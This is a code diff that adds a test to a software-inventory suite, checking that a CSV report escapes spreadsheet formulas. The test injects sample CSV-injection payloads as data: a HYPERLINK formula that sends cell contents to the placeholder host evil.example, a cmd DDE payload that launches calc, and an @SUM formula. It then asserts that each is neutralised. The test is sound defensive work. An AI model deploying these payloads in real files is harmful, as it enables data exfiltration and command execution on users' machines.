@@ -327,6 +327,25 @@ describe('software inventory', () => {
     }
   });
 
+  it('keeps spreadsheet formulas in the CSV export inert', async () => {
+    const cookie = await h.login();
+    await h.request('/api/v1/admin/monitors/git/software/refresh', { method: 'POST', cookie });
+    // Pushes could store any text before versions were cleaned, and upstream data is not ours either.
+    await h.runtime.db.kysely
+      .updateTable('monitor_software')
+      .set({
+        version: '=HYPERLINK("http://evil.example/?x="&A1,"Update")',
+        latest: "-2+3+cmd|' /C calc'!A0",
+        cycle: '@SUM(1+1)',
+      })
+      .where('monitor_id', '=', 'git')
+      .execute();
+    const csv = await (await h.request('/api/v1/software/report.csv', { cookie })).text();
+    expect(csv.split('\n')[1]).toContain(
+      `git,gitea,"'=HYPERLINK(""http://evil.example/?x=""&A1,""Update"")","'-2+3+cmd|' /C calc'!A0","'@SUM(1+1)",`,
+    );
+  });
+
   it('looks up the OSV package of the running major version, and configured packages as they are', async () => {
     const cookie = await h.login();
     const create = (id: string, software: unknown) =>
